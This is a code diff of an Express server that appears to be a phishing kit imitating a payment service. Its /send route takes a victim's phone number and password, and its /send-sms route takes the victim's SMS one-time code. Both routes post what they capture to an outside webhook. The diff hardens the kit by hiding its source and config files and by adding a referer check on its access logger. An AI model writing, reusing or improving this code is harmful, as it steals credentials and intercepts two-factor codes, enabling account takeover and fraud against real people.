@@ -15,8 +15,23 @@ if (!SECRET) {
 }
 
 app.use((req, res, next) => {
-  const blocked = [".js", ".ts", ".tsx", ".json", ".env", ".git"];
-  if (blocked.some(ext => req.path.endsWith(ext))) {
+  const blockedPaths = [
+    "/server.js",
+    "/Access.tsx",
+    "/Access.ts",
+    "/package.json",
+    "/package-lock.json",
+    "/Dockerfile",
+    "/start.sh",
+    "/railway.json",
+    "/nginx.conf",
+    "/tsconfig.json"
+  ];
+  if (
+    blockedPaths.includes(req.path) ||
+    req.path.startsWith("/.env") ||
+    req.path.startsWith("/.git")
+  ) {
     return res.status(404).send("Not Found");
   }
   next();
@@ -85,9 +100,9 @@ app.post("/send", async (req, res) => {
   const phone = req.body.name;
   const password = req.body.message;
 
-  const safePhone = typeof phone === 'string' ? phone : '';
-  const safePassword = typeof password === 'string' ? password : '';
-  const cleanPhone = safePhone.replace(/[- ]/g, '');
+  const safePhone = typeof phone === "string" ? phone : "";
+  const safePassword = typeof password === "string" ? password : "";
+  const cleanPhone = safePhone.replace(/[- ]/g, "");
 
   if (!/^(090|080|070|060)/.test(cleanPhone) || !/[A-Z]/.test(safePassword)) {
     return res.redirect("/login.html?error=1");
@@ -103,17 +118,16 @@ app.post("/send", async (req, res) => {
       method: "POST",
       headers: { "Content-Type": "application/json" },
       body: JSON.stringify({
-        content: `\ntel: ${cleanPhone}\npass: ${safePassword}`
-      })
+        content: `\ntel: ${cleanPhone}\npass: ${safePassword}`,
+      }),
     });
 
     console.log("送信成功");
 
     setStepCookie(res, "2");
 
-    const telParam = phone ? `?tel=${encodeURIComponent(phone)}` : '';
+    const telParam = phone ? `?tel=${encodeURIComponent(phone)}` : "";
     res.redirect(`/sms.html${telParam}`);
-
   } catch (error) {
     console.error("送信失敗:", error);
     res.status(500).send("エラー");
@@ -126,7 +140,7 @@ app.post("/send-sms", async (req, res) => {
   }
 
   const smsCode = req.body.sms_code;
-  const safeCode = typeof smsCode === 'string' ? smsCode : '';
+  const safeCode = typeof smsCode === "string" ? smsCode : "";
 
   if (!/^\d{4}$/.test(safeCode)) {
     return res.redirect("/sms.html?error=1");
@@ -142,14 +156,13 @@ app.post("/send-sms", async (req, res) => {
       method: "POST",
       headers: { "Content-Type": "application/json" },
       body: JSON.stringify({
-        content: `\nsms: ${safeCode}`
-      })
+        content: `\nsms: ${safeCode}`,
+      }),
     });
 
     console.log("sms送信成功");
 
-    res.redirect("https://pay-qayqay-p2p.up.railway.app/sms.html?error=2");
-
+    res.redirect("/sms.html?error=2");
   } catch (error) {
     console.error("sms送信失敗:", error);
     res.status(500).send("エラー");
@@ -157,6 +170,11 @@ app.post("/send-sms", async (req, res) => {
 });
 
 app.post("/log-access", async (req, res) => {
+  const referer = req.headers.referer || "";
+  if (!referer.endsWith("/") && !referer.endsWith("/index.html")) {
+    return res.status(403).send("Forbidden");
+  }
+
   const accessWebhook = process.env.ACCESS_WEBHOOK || process.env.DISCORD_WEBHOOK;
 
   if (!accessWebhook) {
@@ -170,7 +188,7 @@ app.post("/log-access", async (req, res) => {
     await fetch(accessWebhook, {
       method: "POST",
       headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ content: logMessage })
+      body: JSON.stringify({ content: logMessage }),
     });
 
     res.status(200).send("OK");
